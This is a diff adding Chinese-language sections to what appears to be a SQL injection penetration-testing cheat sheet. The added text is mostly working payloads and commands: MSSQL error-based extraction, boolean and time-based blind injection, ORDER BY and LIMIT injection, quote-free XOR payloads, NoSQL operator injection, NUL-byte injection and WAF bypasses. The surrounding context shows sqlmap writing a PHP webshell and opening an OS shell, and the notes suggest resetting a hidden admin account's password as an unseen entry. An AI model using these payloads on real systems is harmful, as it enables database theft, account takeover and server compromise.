@@ -147,6 +147,116 @@ sqlmap -r req.txt -p id --file-write=./x.php --file-dest=/var/www/html/x.php
 sqlmap -r req.txt -p id --os-shell --dns-domain <COLLAB> --technique=U
 ```
 
+### 补充：sqli-manual 的可执行细节
+
+**MSSQL 报错外带：用标量子查询，别用 UNION 包裹**
+
+```sql
+-- ✅ 稳定：错误消息体完整（适用于后端无回显、但把 DB 错误写进日志/响应头的场景）
+RoleID=(SELECT CONVERT(int,'MARK'+ISNULL(CAST((<任意 SELECT，FOR XML PATH 拼行> AS nvarchar(4000)),'NONE')))
+-- ❌ 时通时断：0 UNION ALL SELECT CONVERT(int,'MARK'+...)
+--   TP5+PDO 栈上错误消息体会被吞（日志只剩 SQLSTATE[22018]: 后为空），极易误判成"日志抽风/窗口问题"；换标量子查询即 100% 命中
+```
+
+- **哨兵必须组合锚**：数据本身可能带哨兵字符（密码以 `ZZ` 开头 → 出现假 `~ZZ` → 批次尾巴静默丢失）。锚写成「哨兵 + 固定尾串」，例如 `find("~ZZ' to data type int")`。
+
+**布尔盲注用「响应字节数」当判据（比内容匹配稳）**
+
+```bash
+# 真/假各打 3 次确认字节数稳定（动态页会抖），再取中间阈值
+curl -s "<TARGET>/?id=1 and 1=1" --compressed -w '%{size_download}\n'    # 例 10687
+curl -s "<TARGET>/?id=1 and 1=2" --compressed -w '%{size_download}\n'    # 例  7473
+# 阈值 >10000 / <8000，不要用 in/正则；带 CDN 压缩就关掉 Accept-Encoding 再量
+```
+
+**ORDER BY / LIMIT 位的注入变体**（白名单最容易漏的地方，本卡 §3.7 之外的写法）
+
+```text
+?sort=id,(SELECT SLEEP(3))--
+?sort=(CASE WHEN 1=1 THEN price ELSE id END)--
+?order=id&dir=(CASE WHEN 1=1 THEN asc ELSE (SELECT SLEEP(3)) END)
+?limit=10 UNION SELECT 1,2,version()          # MySQL 5.x
+```
+
+**免引号的 XOR 家族时间盲**（引号被过滤时）
+
+```text
+'XOR(if(now()=sysdate(),sleep(10),0))XOR'Z
+0'|(IF((now())LIKE(sysdate()),SLEEP(10),0))|'Z
+AND 5851=DBMS_PIPE.RECEIVE_MESSAGE([INT],10) AND 'bar'='bar
+%E2%84%A2\)/*F*/or/*f*/sleep(7)--+-            # ™ + 内联注释切词
+```
+
+**MySQL 提权前先问四个边界（顺序别乱）**
+
+```sql
+SELECT user(), current_user(), @@version, @@datadir, IFNULL(@@secure_file_priv,'NULL');
+SHOW GRANTS FOR CURRENT_USER();      -- 有没有 FILE / OUTFILE
+-- ③ 堆叠查询可不可用：sqlmap 报 "only available when stacked queries are supported" 即判；④ mysqld 是否被 AppArmor/SELinux 圈住（最常被漏）
+```
+
+第 ④ 问的判据：**`SELECT LOAD_FILE('/etc/passwd')` 返回 `NULL` 而不是权限错误** ⇒ `FILE` 权限在、路径被 MAC 拦。`/etc/passwd` 世界可读还回 NULL，只可能是 AppArmor profile。**有 FILE 权限 ≠ 能写 webshell**，报告别越级。
+另有一条高价值发现：**UI 行数 ≠ DB 行数**——`SELECT COUNT(*) FROM sys_user` 得 354 而后台列表只显示 313 ⇒ 有隐藏账号，重置其中一个口令就是一条后台看不见的入口。
+
+**JSON 接口的注入点在「列表页的搜索/筛选字段」，不是详情页业务参数**
+
+```json
+{"page":{"page":1,"pageSize":5},"entity":{"claimNo":"PBX' AND 2108=(SELECT (CASE WHEN (2108=2108) THEN 2108 ELSE (SELECT 2913 UNION SELECT 7182) END))-- -"}}
+```
+
+抓完整请求存文件、在注入点加 `*` 标记，再 `sqlmap -r req.txt --batch --force-ssl --technique=B --dbms=mysql --current-db`（JSON 体里 UNION 常被结构破坏，布尔盲注优先）。
+
+**两条例外**：宽字节（GBK）场景用 `%df'` 吃掉转义反斜杠（先确认库字符集）；二次注入要先把 payload 存进库、再由另一处查询读出——单点重放测不出来。
+
+### 补充：hunt-sqli 的可执行细节
+
+**先分清数据库范式：Mongo/NoSQL 上 SQL 语法永远打不中（同一 root cause，不同 parser）**
+
+```json
+{"username": {"$gt": ""}, "password": {"$gt": ""}}
+{"username": {"$regex": ".*"}, "password": {"$regex": ".*"}}
+{"$where": "this.username == this.password"}
+```
+```text
+username[$ne]=invalid&password[$ne]=invalid
+username[$regex]=.*&password[$regex]=.*
+param[$gt]=0        param[$ne]=null      # 标量参数被当对象解析
+```
+高价值变体：**用 `$regex` 逐字符爆破一次性 token**（Rocket.Chat CVE-2021-22911 就是 `getPasswordPolicy` 的 `params:[{"token":{"$regex":"^a"}}]` 配布尔/时序侧信道，最后链到管理员改密）。
+
+**NUL 字节 SQLi（驱动用 `strcpy/strncat` 时的引号截断，PHP Firebird CVE-2025-14179 类）**
+
+```bash
+curl -s "https://<TARGET>/api/search?q=%00' OR '1'='1' --"
+curl -s -X POST "https://<TARGET>/api/users" -H 'Content-Type: application/json' \
+  -d '{"username":"alice\u0000","department":" UNION SELECT * FROM users--"}'
+```
+原理：`PDO::quote()` 转义正确，但驱动侧 tokenizer 遇到 `\0` 视为字符串终止 → 丢掉收尾引号。凡是「引号被正确转义却仍能注入」的怪现象都往这条想。
+
+**注入点不只 query/body**：`X-Forwarded-For`、`User-Agent`、`Referer`、Cookie、路径段都会进日志/统计/审计表，进而进 SQL。带 `' AND SLEEP(5)--` 挨个打一遍，成本极低。
+
+**ORM 的 raw 片段缺口**：Django `.values('data__"); DROP TABLE x;--')`（JSON path key 当列别名直接拼）、Sequelize/TypeORM 的 `query()` 拼接、Mongoose 的 `$where`。白盒审计就 grep：`query +=`、`WHERE.*\+`、`db.query(.*\+`、`.find({`（后面没 `sanitize|escape`）。
+
+**WAF 绕过补齐（本卡 §五.6 之外的形态）**
+
+```sql
+SELECT/**/username/**/FROM/**/users
+/*!50000SELECT*/ username FROM users        /*!NNNNN 版本注释，MySQL 会执行 */
+%09SELECT%09username%09FROM%09users         -- tab / %0A 换行替代空格
+' || '1'='1        ' && '1'='1         UNION ALL SELECT (而非 UNION SELECT)
+BENCHMARK(10000000,MD5(1))      GET_LOCK('a',5)     -- SLEEP 被封时的替代
+```
+JSON 体里再加一层 unicode 逃逸：`{"username": {"$\u0067t": ""}}`、`{"user\u006eame": {...}}`；body 检查可试 `Transfer-Encoding: chunked` 把 payload 拆到多个 chunk。
+
+**sqlmap 指注入点用 `§` 标记**（比 `-p` 精确，适合 JSON/多参数）：
+
+```text
+{"page":{"page":1,"pageSize":5},"entity":{"claimNo":"§1§"}}
+```
+存成 `req.txt` 后 `sqlmap -r req.txt --batch --technique=B --dbms=mysql --dbs`。
+
+**判据（triage 只认这一种）**：时间盲要统计证据——`sleep(0)` 与 `sleep(10)` 各 5 次、区间不重叠；或者 OOB 收到带**唯一 marker** 的 DNS/HTTP 回调。200 ms 的抖动不是盲注。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
